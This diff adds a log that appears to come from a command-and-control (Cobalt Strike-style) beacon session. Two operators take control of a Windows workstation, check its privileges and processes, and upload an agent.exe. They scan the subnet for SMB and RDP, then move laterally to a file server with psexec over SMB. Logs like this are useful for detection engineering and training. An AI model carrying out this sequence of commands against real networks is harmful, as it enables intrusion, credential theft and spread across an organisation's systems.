@@ -1,0 +1,48 @@
+12/08 14:31:02 UTC [metadata] 203.0.113.50 <- 10.10.20.15; computer: WS01; user: jdoe *; process: rundll32.exe; pid: 7344; os: Windows; version: 10.0; build: 19045; beacon arch: x64 (x64)
+12/08 14:31:02 UTC [checkin] initial beacon
+12/08 14:32:10 UTC [input] <neo> sleep 5
+12/08 14:32:10 UTC [task] Tasked beacon to sleep for 5s
+12/08 14:32:41 UTC [input] <neo> shell whoami /groups
+12/08 14:32:41 UTC [task] <T1059> Tasked beacon to run: whoami /groups
+12/08 14:32:46 UTC [checkin] host called home, sent: 49 bytes
+12/08 14:32:47 UTC [output]
+received output:
+
+GROUP INFORMATION
+-----------------
+BUILTIN\Administrators                     Alias            S-1-5-32-544 Mandatory group, Enabled by default, Enabled group, Group owner
+
+12/08 14:33:05 UTC [input] <neo> ps
+12/08 14:33:05 UTC [task] <T1057> Tasked beacon to list processes
+12/08 14:33:10 UTC [checkin] host called home, sent: 12 bytes
+12/08 14:33:11 UTC [output]
+[*] Process List
+
+ PID   PPID  Name                         Arch  Session     User
+ ---   ----  ----                         ----  -------     -----
+ 0     0     [System Process]
+ 4     0     System                       x64   0           NT AUTHORITY\SYSTEM
+ 632   500   lsass.exe                    x64   0           NT AUTHORITY\SYSTEM
+ 2780  612   MsMpEng.exe                  x64   0           NT AUTHORITY\SYSTEM
+ 4120  4088  explorer.exe                 x64   1           CORP\jdoe
+ 6624  4120  OUTLOOK.EXE                  x64   1           CORP\jdoe
+ 7344  4120  rundll32.exe                 x64   1           CORP\jdoe
+
+12/08 14:35:20 UTC [input] <trinity> upload /home/trinity/tools/agent.exe
+12/08 14:35:20 UTC [task] <T1105> Tasked beacon to upload /home/trinity/tools/agent.exe as agent.exe
+12/08 14:35:21 UTC [indicator] file: 9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08 73802 bytes agent.exe
+12/08 14:36:00 UTC [input] <trinity> portscan 10.10.20.0/24 445,3389 arp 1024
+12/08 14:36:00 UTC [task] <T1046> Tasked beacon to scan ports 445,3389 on 10.10.20.0/24
+12/08 14:36:55 UTC [output]
+received output:
+10.10.20.10:445 (platform: 500 version: 10.0 name: DC01 domain: CORP)
+10.10.20.12:445 (platform: 500 version: 10.0 name: FS01 domain: CORP)
+10.10.20.12:3389
+10.10.20.15:445 (platform: 500 version: 10.0 name: WS01 domain: CORP)
+Scanner module is complete
+
+12/08 14:40:12 UTC [input] <neo> jump psexec64 FS01 smb
+12/08 14:40:12 UTC [task] <T1021, T1543.003, T1569.002> Tasked beacon to run windows/beacon_bind_pipe (\\.\pipe\msagent_f1) on FS01 via Service Control Manager (\\FS01\ADMIN$\a1b2c3d.exe)
+12/08 14:40:20 UTC [output]
+received output:
+Started service a1b2c3d on FS01
